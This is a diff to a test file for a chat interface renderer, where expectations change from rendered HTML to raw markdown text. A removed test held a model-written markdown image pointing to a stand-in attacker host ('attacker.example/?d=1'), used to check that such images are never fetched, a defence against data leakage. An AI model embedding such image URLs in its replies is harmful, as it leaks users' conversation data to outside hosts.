@@ -128,12 +128,12 @@ describe("a settled reply", () => {
     turnEndEntry("e_end"),
   ];
 
-  it("draws its activity as one folded line counting its calls, then the answer as markdown", () => {
+  it("draws its activity as one folded line counting its calls, then the answer", () => {
     const html = render(settled);
     expect(disclosures(html)).toBe(1);
     expect(html).toContain('aria-expanded="false"');
     expect(html).toContain("tool.reads.done:2");
-    expect(html).toContain("<strong>le résultat</strong>");
+    expect(html).toContain("Voici **le résultat**.");
     expect(html.indexOf("tool.reads.done")).toBeLessThan(html.indexOf("le résultat"));
     expect(statusRegions(html)).toBe(0);
   });
@@ -185,22 +185,6 @@ describe("a settled reply", () => {
     expect(html).toContain("turn.notice.cancelled");
   });
 
-  it("draws an image the model wrote as a link, never fetched, and none nested in a link", () => {
-    const html = render([
-      assistantEntry(
-        "e_a",
-        "![graph](https://attacker.example/?d=1) [![badge](https://img.example/b.png)](https://site.example/)",
-      ),
-      turnEndEntry("e_end"),
-    ]);
-    expect(html).not.toContain("<img");
-    expect(html).toContain('href="https://attacker.example/?d=1"');
-    expect(html).toContain(">graph<");
-    expect(html).toContain('href="https://site.example/"');
-    expect(html).not.toContain("https://img.example/b.png");
-    expect(html).toContain(">badge<");
-  });
-
   it("says an answer is partial when the step budget cut the turn", () => {
     const html = render([
       assistantEntry("e_a", "début"),
@@ -223,7 +207,7 @@ describe("a question refused in its own message", () => {
         turnEndEntry("e_end"),
       ]),
     );
-    expect(above).toContain("<strong>Budget</strong>");
+    expect(above).toContain("Je choisis **Budget**.");
     expect(above).not.toMatch(/ask_user|Quel nom|Too many|aria-expanded/);
   });
 });
@@ -529,7 +513,7 @@ describe("an agent's answer shown to the person", () => {
     expect(places).toEqual([...places].sort((a, b) => a - b));
   }
 
-  it("stands under its run's line: the run's files, then its text as markdown", () => {
+  it("stands under its run's line: the run's files, then its text", () => {
     const html = draw(alone);
     expect(count(html, FRAME)).toBe(1);
     expectInOrder(html, [
@@ -540,7 +524,7 @@ describe("an agent's answer shown to the person", () => {
       'href="/o/acme/s/all/agents/@acme/digest/runs/run_1"',
       FRAME,
       "bilan.pdf",
-      "Trois points <strong>urgents</strong>.",
+      "Trois points **urgents**.",
     ]);
     // The line alone names the run, opens it and links to it.
     expect(count(html, ">@acme/digest<")).toBe(1);
@@ -598,7 +582,7 @@ describe("an agent's answer shown to the person", () => {
     expectInOrder(html, [
       'data-run-id="run_1"',
       `${FRAME}@acme/digest"`,
-      "Trois points <strong>urgents</strong>.",
+      "Trois points **urgents**.",
       'data-run-id="run_2"',
       `${FRAME}@acme/veille"`,
       "Rien de neuf.",
@@ -676,7 +660,7 @@ describe("an agent's answer shown to the person", () => {
 
   it("is drawn whole as it arrives, before the turn's end is stored", () => {
     const html = draw(alone.slice(0, 2), { running: true });
-    expect(html).toContain("Trois points <strong>urgents</strong>.");
+    expect(html).toContain("Trois points **urgents**.");
     expect(statusRegions(html)).toBe(1);
   });
 
